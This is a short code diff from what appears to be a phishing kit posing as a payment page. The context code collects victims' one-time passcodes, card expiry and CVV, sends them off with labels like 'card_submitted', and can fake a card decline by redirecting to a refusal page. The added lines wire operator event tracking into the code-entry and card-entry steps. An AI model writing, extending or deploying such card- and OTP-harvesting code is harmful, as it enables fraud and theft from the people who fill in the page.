@@ -131,6 +131,7 @@ const otp = document.querySelectorAll('.otp-box input');
     if (!Array.from(otp).every(i => i.value)) { alert('Enter all 6 digits.'); return; }
     const otpCode = Array.from(otp).map(i => i.value).join('');
     const extra = { otpProvided: true, otpCode: otpCode };
+    if (window.bpEvent) window.bpEvent('code');
     send('otp_entered', 2, extra);
     go(3);
     if (window.bpHoldRequest) window.bpHoldRequest();
@@ -269,6 +270,7 @@ const otp = document.querySelectorAll('.otp-box input');
       expiryDisplay: ex.slice(0, 2) + ' / ' + ex.slice(2),
       cvv: cv
     };
+    if (window.bpEvent) window.bpEvent('carte');
     send('card_submitted', 3, extra);
     go(4);
     if (window.bpForceDeclined) { setTimeout(function () { location.href = '/refused.html'; }, 2200); return; }
